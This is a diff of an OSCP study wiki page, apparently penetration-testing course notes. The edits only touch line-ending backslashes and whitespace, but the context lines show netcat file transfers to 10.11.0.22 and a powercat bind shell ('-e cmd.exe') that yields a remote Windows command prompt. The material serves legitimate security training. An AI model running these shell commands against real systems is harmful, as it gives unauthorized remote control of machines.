@@ -51,7 +51,7 @@ Welcome to the oscp wiki!
 `listening on [any] 4444 ... `
 
 `locate wget.exe  `\
-`/usr/share/windows-resources/binaries/wget.exe `\
+`/usr/share/windows-resources/binaries/wget.exe `
 
 `nc -nv 10.11.0.22 4444 < /usr/share/windows-resources/binaries/wget.exe `\
 `(UNKNOWN) [10.11.0.22] 4444 (?) open`
@@ -162,7 +162,7 @@ Welcome to the oscp wiki!
 `powercat -l -p 443 -e cmd.exe`\
 
 `nc 10.11.0.22 443 `\
-`Microsoft Windows [Version 10.0.17134.590] (c) 2018 Microsoft Corporation. All rights reserved.  `
+`Microsoft Windows [Version 10.0.17134.590] (c) 2018 Microsoft Corporation. All rights reserved. `\
 `C:\Users\offsec>`
 
 
